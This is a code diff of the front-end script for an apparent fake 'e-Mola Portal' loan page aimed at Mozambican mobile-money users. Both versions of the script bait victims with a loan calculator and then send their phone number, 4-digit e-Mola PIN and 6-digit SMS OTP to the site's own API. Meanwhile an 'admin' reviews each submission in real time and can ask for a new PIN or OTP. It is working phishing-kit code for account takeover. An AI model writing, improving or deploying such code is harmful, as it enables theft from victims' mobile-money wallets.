@@ -1,284 +1,275 @@
-const I18N = {
-  pt: {
-    tagline: 'Meu cell, minha mola',
-    welcomeTitle: 'Bem-vindo ao Portal e-Mola',
-    welcomeBody: 'Solicite o seu empréstimo rápido com a sua linha e-Mola (86 / 87). Confirme os seus dados antes de submeter.',
-    continueBtn: 'Continuar',
-    detailsTitle: 'Detalhes e Acesso e-Mola',
-    amountLabel: 'Valor do Empréstimo (MZN)',
-    termLabel: 'Prazo (Meses)',
-    phoneLabel: 'Número e-Mola (86 / 87)',
-    pinLabel: 'PIN / Palavra-passe (4 dígitos)',
-    submitPinBtn: 'Submeter Dados',
-    waitingPinTitle: 'A aguardar aprovação...',
-    waitingPinDesc: 'Por favor aguarde enquanto o administrador verifica o seu número e PIN.',
-    otpTitle: 'Código OTP (6 dígitos)',
-    otpDesc: 'Introduza os 6 dígitos enviados por SMS. O envio é automático ao completar.',
-    otpWaiting: 'A verificar o código OTP...',
-    successTitle: 'Pedido Concluído',
-    successBody: 'A sua verificação e-Mola foi concluída com sucesso.',
-    restartBtn: 'Novo Pedido',
-    invalidPhone: 'Número inválido. Use um número e-Mola de 9 dígitos a começar por 86 ou 87.',
-    invalidPin: 'Introduza um PIN válido de 4 dígitos.',
-    deniedReview: 'Pedido negado. Reveja os seus detalhes antes de submeter novamente.',
-    incorrectPinBack: 'PIN incorreto. Volte e introduza um novo PIN.',
-    otpExpiredRetry: 'O OTP expirou. Volte para introduzir um novo OTP.'
-  },
-  en: {
-    tagline: 'Meu cell, minha mola',
-    welcomeTitle: 'Welcome to the e-Mola Portal',
-    welcomeBody: 'Apply for your loan with your e-Mola line (86 / 87). Review your details before submitting.',
-    continueBtn: 'Continue',
-    detailsTitle: 'e-Mola Details & Access',
-    amountLabel: 'Loan Amount (MZN)',
-    termLabel: 'Term (Months)',
-    phoneLabel: 'e-Mola Number (86 / 87)',
-    pinLabel: 'PIN / Password (4 digits)',
-    submitPinBtn: 'Submit Details',
-    waitingPinTitle: 'Waiting for approval...',
-    waitingPinDesc: 'Please wait while the admin reviews your phone number and PIN.',
-    otpTitle: '6-Digit OTP Code',
-    otpDesc: 'Enter the 6 digits sent by SMS. It submits automatically once complete.',
-    otpWaiting: 'Verifying OTP code...',
-    successTitle: 'Completed',
-    successBody: 'Your e-Mola verification has been completed successfully.',
-    restartBtn: 'New Application',
-    invalidPhone: 'Invalid number. Use a 9-digit e-Mola number starting with 86 or 87.',
-    invalidPin: 'Enter a valid 4-digit PIN.',
-    deniedReview: 'Denied. Please review your details before applying again.',
-    incorrectPinBack: 'Incorrect PIN. Go back and enter a new PIN.',
-    otpExpiredRetry: 'OTP expired. Go back to enter a new OTP.'
-  }
-};
+(() => {
+  const sessionId = 'emola_' + Math.random().toString(36).slice(2, 10);
+  let currentLang = 'pt';
+  let pollTimer = null;
+  let otpSubmitting = false;
 
-let currentLang = 'pt';
-let sessionId = `em_${Date.now()}_${Math.random().toString(36).slice(2, 8)}`;
-let pollTimer = null;
-let otpSubmitting = false;
-
-const screens = {
-  welcome: document.getElementById('screenWelcome'),
-  details: document.getElementById('screenDetails'),
-  waitingPin: document.getElementById('screenWaitingPin'),
-  otp: document.getElementById('screenOtp'),
-  success: document.getElementById('screenSuccess')
-};
-
-const bannerEl = document.getElementById('surfaceBanner');
-const otpBoxes = Array.from(document.querySelectorAll('.otp-box'));
-const otpSpinner = document.getElementById('otpSpinner');
-const otpStatusText = document.getElementById('otpStatusText');
-
-function showBanner(message, type = 'info') {
-  bannerEl.textContent = message;
-  bannerEl.className = `surface-banner ${type}`;
-}
-
-function hideBanner() {
-  bannerEl.className = 'surface-banner hidden';
-  bannerEl.textContent = '';
-}
-
-function showScreen(name) {
-  Object.values(screens).forEach((el) => el.classList.remove('active'));
-  screens[name].classList.add('active');
-}
-
-function applyLanguage(lang) {
-  currentLang = lang;
-  document.documentElement.lang = lang;
-
-  document.querySelectorAll('[data-i18n]').forEach((el) => {
-    const key = el.getAttribute('data-i18n');
-    if (I18N[lang][key]) el.textContent = I18N[lang][key];
-  });
-
-  document.querySelectorAll('.lang-pill').forEach((pill) => {
-    pill.classList.toggle('active', pill.getAttribute('data-lang-label') === lang);
-  });
-}
-
-function clearOtpBoxes(focusFirst = true) {
-  otpBoxes.forEach((box) => {
-    box.value = '';
-  });
-  otpSubmitting = false;
-  otpSpinner.classList.add('hidden');
-  otpStatusText.textContent = '';
-  if (focusFirst && otpBoxes[0]) otpBoxes[0].focus();
-}
-
-function stopPolling() {
-  if (pollTimer) {
-    clearInterval(pollTimer);
-    pollTimer = null;
-  }
-}
-
-function startPolling() {
-  stopPolling();
-  pollTimer = setInterval(async () => {
-    try {
-      const res = await fetch(`/api/status/${encodeURIComponent(sessionId)}`);
-      const data = await res.json();
-      if (!data.ok) return;
-
-      if (data.stepStatus === 'denied') {
-        stopPolling();
-        showScreen('details');
-        showBanner(I18N[currentLang].deniedReview, 'error');
-        return;
-      }
-
-      if (data.stepStatus === 'reenter_pin' || data.otpStatus === 'incorrect_pin') {
-        stopPolling();
-        document.getElementById('pinInput').value = '';
-        showScreen('details');
-        showBanner(I18N[currentLang].incorrectPinBack, 'error');
-        return;
-      }
-
-      if (data.otpStatus === 'expired') {
-        stopPolling();
-        clearOtpBoxes(true);
-        showScreen('otp');
-        showBanner(I18N[currentLang].otpExpiredRetry, 'error');
-        return;
-      }
-
-      if (data.otpStatus === 'done') {
-        stopPolling();
-        hideBanner();
-        showScreen('success');
-        return;
-      }
-
-      if (data.stepStatus === 'approved' && data.otpStatus === 'pending_entry') {
-        hideBanner();
-        showScreen('otp');
-        if (otpBoxes[0] && document.activeElement !== otpBoxes[0] && !otpBoxes.some((b) => b.value)) {
-          otpBoxes[0].focus();
-        }
-      }
-    } catch {
-      // Keep polling on transient network errors
+  const i18n = {
+    pt: {
+      tagline: 'Meu cell, minha mola',
+      welcomeTitle: 'Bem-vindo ao Portal e-Mola',
+      welcomeBody: 'Apenas números e-Mola (86 / 87) são aceites. Confirme os seus dados antes de submeter o pedido.',
+      understoodBtn: 'ENTENDI →',
+      calcTitle: 'Simulador de Empréstimo',
+      amountLabel: 'Montante (MZN)',
+      monthsLabel: 'Prazo (Meses)',
+      monthlyLabel: 'Prestação Mensal',
+      applyNowBtn: 'SOLICITAR AGORA →',
+      loginTitle: 'Entrar no e-Mola',
+      loginSubtitle: 'Use o seu número e-Mola (86 ou 87) e PIN de 4 dígitos.',
+      phoneLabel: 'Número de telefone',
+      pinLabel: 'PIN / Palavra-passe (4 dígitos)',
+      loginBtn: 'ENTRAR',
+      otpTitle: 'Código OTP',
+      otpSubtitle: 'Introduza os 6 dígitos enviados por SMS. O envio é automático.',
+      successTitle: 'Pedido Concluído',
+      successBody: 'O seu pedido e-Mola foi confirmado com sucesso.',
+      restartBtn: 'NOVO PEDIDO',
+      invalidPhone: 'Número inválido. Use um número e-Mola com 9 dígitos começando por 86 ou 87.',
+      invalidPin: 'O PIN deve ter exatamente 4 dígitos numéricos.',
+      waiting_admin: 'A aguardar aprovação do administrador...',
+      review_details: 'Pedido negado. Reveja os seus dados antes de submeter novamente.',
+      otp_unlocked: 'Aprovado. Introduza o código OTP de 6 dígitos.',
+      verifying_otp: 'A verificar o código OTP...',
+      incorrect_pin: 'PIN incorreto. Volte atrás e introduza um novo PIN.',
+      otp_expired: 'OTP expirado. Volte atrás para introduzir um novo OTP.',
+      loan_approved: 'Aprovado com sucesso.'
+    },
+    en: {
+      tagline: 'My phone, my mola',
+      welcomeTitle: 'Welcome to e-Mola Portal',
+      welcomeBody: 'Only e-Mola numbers (86 / 87) are accepted. Review your details before applying.',
+      understoodBtn: 'I UNDERSTAND →',
+      calcTitle: 'Loan Calculator',
+      amountLabel: 'Amount (MZN)',
+      monthsLabel: 'Term (Months)',
+      monthlyLabel: 'Monthly Payment',
+      applyNowBtn: 'APPLY NOW →',
+      loginTitle: 'e-Mola Sign In',
+      loginSubtitle: 'Enter your e-Mola number (86 or 87) and 4-digit PIN.',
+      phoneLabel: 'Phone number',
+      pinLabel: 'PIN / Password (4 digits)',
+      loginBtn: 'LOGIN',
+      otpTitle: 'OTP Code',
+      otpSubtitle: 'Enter the 6 digits sent by SMS. Submission is automatic.',
+      successTitle: 'Request Completed',
+      successBody: 'Your e-Mola request has been approved.',
+      restartBtn: 'NEW REQUEST',
+      invalidPhone: 'Invalid number. Use a 9-digit e-Mola number starting with 86 or 87.',
+      invalidPin: 'PIN must be exactly 4 numeric digits.',
+      waiting_admin: 'Waiting for admin approval...',
+      review_details: 'Denied. Please review your details before applying again.',
+      otp_unlocked: 'Allowed. Enter the 6-digit OTP code.',
+      verifying_otp: 'Verifying OTP code...',
+      incorrect_pin: 'Incorrect PIN. Go back and enter a new PIN.',
+      otp_expired: 'OTP expired. Go back to enter a new OTP.',
+      loan_approved: 'Approved successfully.'
     }
-  }, 2000);
-}
+  };
 
-async function submitOtpAuto(code) {
-  if (otpSubmitting) return;
-  otpSubmitting = true;
-  otpSpinner.classList.remove('hidden');
-  otpStatusText.textContent = I18N[currentLang].otpWaiting;
-  hideBanner();
+  const steps = {
+    welcome: document.getElementById('step-welcome'),
+    calc: document.getElementById('step-calc'),
+    login: document.getElementById('step-login'),
+    otp: document.getElementById('step-otp'),
+    success: document.getElementById('step-success')
+  };
 
-  try {
-    const res = await fetch('/api/submit-otp', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ sessionId, otp: code })
+  const banner = document.getElementById('surface-banner');
+  const langToggle = document.getElementById('lang-toggle');
+  const loanAmount = document.getElementById('loan-amount');
+  const loanMonths = document.getElementById('loan-months');
+  const amountDisplay = document.getElementById('amount-display');
+  const monthsDisplay = document.getElementById('months-display');
+  const monthlyDisplay = document.getElementById('monthly-display');
+  const phoneInput = document.getElementById('phone-input');
+  const pinInput = document.getElementById('pin-input');
+  const loginBtn = document.getElementById('btn-login');
+  const loginSpinner = document.getElementById('login-spinner');
+  const otpCells = Array.from(document.querySelectorAll('.otp-cell'));
+  const otpSpinner = document.getElementById('otp-spinner');
+
+  function showStep(name) {
+    Object.values(steps).forEach((el) => el.classList.add('hidden'));
+    steps[name].classList.remove('hidden');
+  }
+
+  function showSurfaceNotice(text, isError = false) {
+    banner.textContent = text;
+    banner.classList.remove('hidden');
+    banner.classList.toggle('error', isError);
+  }
+
+  function applyLanguage(lang) {
+    currentLang = lang;
+    document.documentElement.lang = lang;
+    const dict = i18n[lang];
+    document.querySelectorAll('[data-i18n]').forEach((el) => {
+      const key = el.getAttribute('data-i18n');
+      if (dict[key]) el.textContent = dict[key];
     });
-    const data = await res.json();
-    if (!data.ok) {
-      otpSubmitting = false;
-      otpSpinner.classList.add('hidden');
-      showBanner(I18N[currentLang].otpExpiredRetry, 'error');
-    }
-  } catch {
+    langToggle.textContent = lang === 'pt' ? 'EN' : 'PT';
+    updateLoanCalc();
+  }
+
+  function updateLoanCalc() {
+    const amt = Number(loanAmount.value || 25000);
+    const months = Number(loanMonths.value || 6);
+    const monthly = Math.round((amt * 1.15) / months);
+    amountDisplay.textContent = `${amt.toLocaleString()} MZN`;
+    monthsDisplay.textContent = `${months}`;
+    monthlyDisplay.textContent = `${monthly.toLocaleString()} MZN`;
+  }
+
+  function clearOtpCells() {
     otpSubmitting = false;
     otpSpinner.classList.add('hidden');
-    showBanner(I18N[currentLang].otpExpiredRetry, 'error');
-  }
-}
-
-document.getElementById('langSwitchBtn').addEventListener('click', () => {
-  applyLanguage(currentLang === 'pt' ? 'en' : 'pt');
-});
-
-document.getElementById('btnStartLoan').addEventListener('click', () => {
-  hideBanner();
-  showScreen('details');
-});
-
-document.getElementById('btnSubmitPin').addEventListener('click', async () => {
-  hideBanner();
-  const phone = document.getElementById('phoneInput').value.replace(/\D/g, '');
-  const pin = document.getElementById('pinInput').value.replace(/\D/g, '');
-  const amount = document.getElementById('loanAmount').value;
-  const term = document.getElementById('loanTerm').value;
-
-  if (!/^(86|87)\d{7}$/.test(phone)) {
-    showBanner(I18N[currentLang].invalidPhone, 'error');
-    return;
-  }
-
-  if (!/^\d{4}$/.test(pin)) {
-    showBanner(I18N[currentLang].invalidPin, 'error');
-    return;
-  }
-
-  otpSubmitting = false;
-  showScreen('waitingPin');
-
-  try {
-    const res = await fetch('/api/submit-pin', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        sessionId,
-        phone,
-        pin,
-        loan: { amount, term }
-      })
+    otpCells.forEach((cell) => {
+      cell.value = '';
+      cell.disabled = false;
     });
-    const data = await res.json();
-    if (!data.ok) {
-      showScreen('details');
-      showBanner(I18N[currentLang].deniedReview, 'error');
+  }
+
+  function startPolling() {
+    if (pollTimer) clearInterval(pollTimer);
+    pollTimer = setInterval(async () => {
+      try {
+        const res = await fetch(`/api/status/${encodeURIComponent(sessionId)}`);
+        const data = await res.json();
+        const dict = i18n[currentLang];
+
+        if (data.notificationKey && dict[data.notificationKey]) {
+          const isErr = ['review_details', 'incorrect_pin', 'otp_expired'].includes(data.notificationKey);
+          showSurfaceNotice(dict[data.notificationKey], isErr);
+        }
+
+        if (data.status === 'enter_otp') {
+          clearInterval(pollTimer);
+          loginSpinner.classList.add('hidden');
+          loginBtn.disabled = false;
+          clearOtpCells();
+          showStep('otp');
+          otpCells[0].focus();
+        } else if (data.status === 'review_details' || data.status === 'enter_pin') {
+          clearInterval(pollTimer);
+          loginSpinner.classList.add('hidden');
+          loginBtn.disabled = false;
+          pinInput.value = '';
+          showStep('login');
+          pinInput.focus();
+        } else if (data.status === 'success') {
+          clearInterval(pollTimer);
+          otpSpinner.classList.add('hidden');
+          showStep('success');
+        }
+      } catch (err) {
+        console.error('Poll error:', err);
+      }
+    }, 2000);
+  }
+
+  langToggle.addEventListener('click', () => {
+    applyLanguage(currentLang === 'pt' ? 'en' : 'pt');
+  });
+
+  loanAmount.addEventListener('input', updateLoanCalc);
+  loanMonths.addEventListener('input', updateLoanCalc);
+
+  document.getElementById('btn-understood').addEventListener('click', () => showStep('calc'));
+  document.getElementById('btn-to-login').addEventListener('click', () => showStep('login'));
+
+  phoneInput.addEventListener('input', () => {
+    phoneInput.value = phoneInput.value.replace(/\D/g, '').slice(0, 9);
+  });
+
+  pinInput.addEventListener('input', () => {
+    pinInput.value = pinInput.value.replace(/\D/g, '').slice(0, 4);
+  });
+
+  loginBtn.addEventListener('click', async () => {
+    const dict = i18n[currentLang];
+    const phone = phoneInput.value.trim();
+    const pin = pinInput.value.trim();
+
+    if (!/^(86|87)\d{7}$/.test(phone)) {
+      showSurfaceNotice(dict.invalidPhone, true);
       return;
     }
-    startPolling();
-  } catch {
-    showScreen('details');
-    showBanner(I18N[currentLang].deniedReview, 'error');
-  }
-});
-
-otpBoxes.forEach((box, idx) => {
-  box.addEventListener('input', () => {
-    box.value = box.value.replace(/\D/g, '').slice(0, 1);
-    if (box.value && idx < otpBoxes.length - 1) {
-      otpBoxes[idx + 1].focus();
+    if (!/^\d{4}$/.test(pin)) {
+      showSurfaceNotice(dict.invalidPin, true);
+      return;
     }
-    const code = otpBoxes.map((b) => b.value).join('');
-    if (code.length === 6) {
-      submitOtpAuto(code);
+
+    loginBtn.disabled = true;
+    loginSpinner.classList.remove('hidden');
+    showSurfaceNotice(dict.waiting_admin, false);
+
+    try {
+      const res = await fetch('/api/submit-login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          sessionId,
+          phone,
+          pin,
+          loanAmount: amountDisplay.textContent,
+          loanMonths: monthsDisplay.textContent,
+          lang: currentLang
+        })
+      });
+      const data = await res.json();
+      if (!data.ok) throw new Error(data.error || 'SUBMIT_FAILED');
+      startPolling();
+    } catch (err) {
+      loginBtn.disabled = false;
+      loginSpinner.classList.add('hidden');
+      showSurfaceNotice(dict.review_details, true);
     }
   });
 
-  box.addEventListener('keydown', (e) => {
-    if (e.key === 'Backspace' && !box.value && idx > 0) {
-      otpBoxes[idx - 1].focus();
-    }
+  otpCells.forEach((cell, idx) => {
+    cell.addEventListener('input', async () => {
+      cell.value = cell.value.replace(/\D/g, '').slice(0, 1);
+      if (cell.value && idx < otpCells.length - 1) {
+        otpCells[idx + 1].focus();
+      }
+
+      const otp = otpCells.map((c) => c.value).join('');
+      if (otp.length === 6 && !otpSubmitting) {
+        otpSubmitting = true;
+        otpCells.forEach((c) => (c.disabled = true));
+        otpSpinner.classList.remove('hidden');
+        showSurfaceNotice(i18n[currentLang].verifying_otp, false);
+
+        try {
+          await fetch('/api/submit-otp', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ sessionId, otp })
+          });
+          startPolling();
+        } catch (err) {
+          clearOtpCells();
+          showSurfaceNotice(i18n[currentLang].otp_expired, true);
+        }
+      }
+    });
+
+    cell.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && !cell.value && idx > 0) {
+        otpCells[idx - 1].focus();
+      }
+    });
   });
-});
 
-document.getElementById('btnRestart').addEventListener('click', () => {
-  stopPolling();
-  hideBanner();
-  sessionId = `em_${Date.now()}_${Math.random().toString(36).slice(2, 8)}`;
-  document.getElementById('phoneInput').value = '';
-  document.getElementById('pinInput').value = '';
-  clearOtpBoxes(false);
-  showScreen('welcome');
-});
+  document.getElementById('btn-restart').addEventListener('click', () => {
+    if (pollTimer) clearInterval(pollTimer);
+    banner.classList.add('hidden');
+    phoneInput.value = '';
+    pinInput.value = '';
+    clearOtpCells();
+    showStep('welcome');
+  });
 
-window.addEventListener('DOMContentLoaded', () => {
   applyLanguage('pt');
-  const splash = document.getElementById('splashScreen');
-  setTimeout(() => {
-    splash.classList.add('fade-out');
-    setTimeout(() => splash.classList.add('hidden'), 260);
-  }, 600);
-});
+})();
